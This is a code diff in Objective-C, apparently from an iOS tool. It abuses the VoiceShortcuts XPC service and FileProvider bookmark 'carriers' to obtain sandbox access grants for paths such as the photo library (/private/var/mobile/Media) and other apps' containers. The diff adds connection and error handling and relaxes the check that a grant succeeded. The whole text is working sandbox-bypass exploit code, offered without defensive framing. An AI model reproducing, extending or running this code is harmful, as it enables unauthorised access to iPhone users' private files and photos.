+    if (gCarrierBM.length && gCarrierBlob.length) {
+        if (outBM) *outBM = gCarrierBM;
+        if (outBlob) *outBlob = gCarrierBlob;
+        if (outDomain) *outDomain = @"";
+        [lock unlock];
+        return YES;
+    }
+    BOOL wasConnected = gConnected && gProxy && gConn;
+    [lock unlock];
+
+    if (!wasConnected) {
+        NSDictionary *c = hd_connect();
+        if (![c[@"ok"] boolValue]) {
+            if (outError) *outError = [NSString stringWithFormat:@"XPC connect failed: %@",
+                                       c[@"detail"] ?: c[@"error"] ?: c[@"control"] ?: @"unknown"];
+            return NO;
+        }
+    }
+
+    CFAbsoluteTime now = CFAbsoluteTimeGetCurrent();
+    [lock lock];
+    if (gCarrierSearched && now - gLastCarrierAttempt < kHDCarrierSearchRetry) {
+        BOOL cached = gCarrierBM.length && gCarrierBlob.length;
+        if (cached) {
+            if (outBM) *outBM = gCarrierBM;
+            if (outBlob) *outBlob = gCarrierBlob;
+            if (outDomain) *outDomain = @"";
+        } else if (outError) {
+            *outError = @"no FileProvider carrier (choose a folder in On My iPhone via Carrier Folder)";
+        }
+        [lock unlock];
+        return cached;
+    }
+    gCarrierSearched = YES;
+    gLastCarrierAttempt = now;
+    [lock unlock];
+
+    NSData *bm = nil;
+    NSString *blob = nil;
+    NSData *saved = [[NSUserDefaults standardUserDefaults] dataForKey:kHDCarrierPref];
+    if (HDCarrierFromBookmark(saved, &bm, &blob)) {
+        HDInstallCarrier(bm, blob);
+        L(@"using saved FileProvider carrier");
+    } else {
+        if (saved) [[NSUserDefaults standardUserDefaults] removeObjectForKey:kHDCarrierPref];
+        if (HDFindAutomaticCarrier(&bm, &blob)) {
+            HDInstallCarrier(bm, blob);
+        }
+    }
+    BOOL ok = bm.length && blob.length;
+    if (!ok) {
+        L(@"no FileProvider carrier found automatically");
+        if (outError) *outError = @"no FileProvider carrier (choose a folder in On My iPhone via Carrier Folder)";
+        return NO;
+    }
     if (outBM) *outBM = bm;
     if (outBlob) *outBlob = blob;
-    if (outDomain) *outDomain = dom;
+    if (outDomain) *outDomain = @"";
     return YES;
+}
+
+NSDictionary *hd_set_carrier_url(NSURL *url) {
+    if (!url.isFileURL) return @{ @"ok": @NO, @"error": @"not a file URL" };
+    NSData *bm = nil;
+    NSString *blob = nil;
+    if (!HDCarrierFromURL(url, url.lastPathComponent ?: @"picked folder", &bm, &blob)) {
+        return @{ @"ok": @NO, @"error": @"В этой папке нет FileProvider-идентификатора. Выберите папку в «На iPhone» (On My iPhone)." };
+    }
+    HDInstallCarrier(bm, blob);
+    L(@"carrier saved from picked folder (%lu bytes)", (unsigned long)bm.length);
+    return @{ @"ok": @YES, @"bookmarkBytes": @(bm.length) };
+}
+
+BOOL hd_has_carrier(void) {
+    NSRecursiveLock *lock = HDStateLock();
+    [lock lock];
+    BOOL cached = gCarrierBM.length && gCarrierBlob.length;
+    [lock unlock];
+    if (cached) return YES;
+    NSData *saved = [[NSUserDefaults standardUserDefaults] dataForKey:kHDCarrierPref];
+    if (HDCarrierFromBookmark(saved, NULL, NULL)) return YES;
+    NSString *ownDocs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+    if (ownDocs.length && HDCarrierFromBookmark(BookmarkFor(ownDocs, NULL), NULL, NULL)) return YES;
+    NSString *docs = @"/private/var/mobile/Library/Mobile Documents";
+    if (HDCarrierFromBookmark(BookmarkFor(docs, NULL), NULL, NULL)) return YES;
+    if (HDCarrierFromBookmark(BookmarkFor([docs stringByAppendingPathComponent:@"com~apple~CloudDocs"], NULL), NULL, NULL)) return YES;
+    return NO;
 }
 
 
 static NSDictionary *ProbeProviderDomainTimeout(NSString *prov, NSString *domOverride,
                                                 NSString *item, NSTimeInterval timeout) {
     NSData *bm; NSString *blob, *dom;
-    if (!FPCarrier(&bm, &blob, &dom))
-        return @{ @"provider": prov, @"state": @"error", @"error": @"no carrier bookmark" };
+    NSString *carrierError = nil;
+    if (!FPCarrier(&bm, &blob, &dom, &carrierError))
+        return @{ @"provider": prov, @"state": @"error",
+                  @"error": carrierError ?: @"no carrier bookmark" };
     // nil means "reuse the carrier domain"; an empty string is a real empty
     // domain and must serialize as `provider//item`. The old length check made
     // every intended empty-domain probe silently reuse CloudDocs' UUID.
@@ -985,7 +1508,10 @@ static NSDictionary<NSString *, NSNumber *> *BuildInoMap(void) {
 static unsigned long long ResolveInodeByWalk(NSString *path);
 
 NSDictionary *hd_fid_grant(NSString *path) {
-    if (!gProxy) hd_connect();
+    NSDictionary *c = hd_connect();
+    if (![c[@"ok"] boolValue])
+        return @{ @"ok": @NO, @"path": path, @"stage": @"connect",
+                  @"error": c[@"detail"] ?: c[@"error"] ?: @"XPC connect failed", @"connect": c };
     NSDictionary<NSString *, NSNumber *> *map = BuildInoMap();
     NSNumber *ino = map[path];
     if (!ino) {
@@ -1149,19 +1675,37 @@ static NSArray<NSString *> *BookmarkKeySummary(NSData *bm) {
 static NSDictionary *ReplyShapeResolveWithReplyTimeout(NSData *bm, NSString *label, NSData **outReply,
                                                         NSTimeInterval timeout, BOOL releaseScopes) {
     if (!bm.length) return @{ @"label": label, @"state": @"no-bookmark" };
+    NSRecursiveLock *stateLock = HDStateLock();
+    [stateLock lock];
+    id conn = gConn;
+    [stateLock unlock];
+    if (!conn) return @{ @"label": label, @"state": @"connect", @"error": @"no VoiceShortcuts connection" };
     __block id wrapper = nil;
     __block NSData *reply = nil;
     __block NSError *replyError = nil;
+    __block NSError *xpcError = nil;
     dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    [gProxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *b, NSError *e) {
-        wrapper = w;
-        reply = b;
-        replyError = e;
+    id<HDVoiceShortcuts> proxy = [(id<HDXPCConnection>)conn remoteObjectProxyWithErrorHandler:^(NSError *e) {
+        if (!xpcError) xpcError = e;
         dispatch_semaphore_signal(sem);
     }];
+    @try {
+        [proxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *b, NSError *e) {
+            wrapper = w;
+            reply = b;
+            replyError = e;
+            dispatch_semaphore_signal(sem);
+        }];
+    } @catch (NSException *ex) {
+        return @{ @"label": label, @"state": @"exception", @"error": ex.reason ?: ex.name };
+    }
     if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW,
             (int64_t)(timeout * NSEC_PER_SEC))) != 0)
-        return @{ @"label": label, @"state": @"timeout" };
+        return @{ @"label": label, @"state": @"timeout", @"error": @"no reply" };
+    if (xpcError && !wrapper && !replyError)
+        return @{ @"label": label, @"state": @"xpc-error",
+                  @"error": [NSString stringWithFormat:@"%@ %ld %@", xpcError.domain,
+                             (long)xpcError.code, xpcError.localizedDescription ?: @""] };
 
     NSData *scope = nil, *promiseScope = nil, *originalScope = nil;
     NSString *url = nil, *promiseURL = nil, *originalURL = nil;
@@ -1276,10 +1820,16 @@ NSDictionary *hd_photos_grant(NSString *path) {
     NSString *mediaRoot = @"/private/var/mobile/Media";
     NSString *containersRoot = @"/private/var/mobile/Containers";
     NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
-    if (!gProxy) hd_connect();
+    NSDictionary *c = hd_connect();
+    if (![c[@"ok"] boolValue])
+        return @{ @"ok": @NO, @"stage": @"connect",
+                  @"error": c[@"detail"] ?: c[@"error"] ?: @"XPC connect failed", @"connect": c };
     NSData *carrier = nil;
     NSString *blob = nil, *domain = nil;
-    if (!FPCarrier(&carrier, &blob, &domain)) return @{ @"ok": @NO, @"error": @"no carrier" };
+    NSString *carrierError = nil;
+    if (!FPCarrier(&carrier, &blob, &domain, &carrierError))
+        return @{ @"ok": @NO, @"stage": @"carrier",
+                  @"error": carrierError ?: @"no FileProvider carrier" };
 
     // Containers is reached by climbing one level less than Media.
     NSString *item = nil;
@@ -1294,8 +1844,10 @@ NSDictionary *hd_photos_grant(NSString *path) {
     }
 
     NSMutableDictionary *result = [TraversalResolve(carrier, blob, item, canonical) mutableCopy];
+    // A resolved-path mismatch is not fatal (the token can cover a parent
+    // folder); what proves the grant is that the target opens after it.
     result[@"ok"] = @([result[@"state"] isEqualToString:@"wrapper"] &&
-                      [result[@"urlMatches"] boolValue] && [result[@"afterOpenError"] intValue] == 0);
+                      [result[@"afterOpenError"] intValue] == 0);
     return result;
 }
 
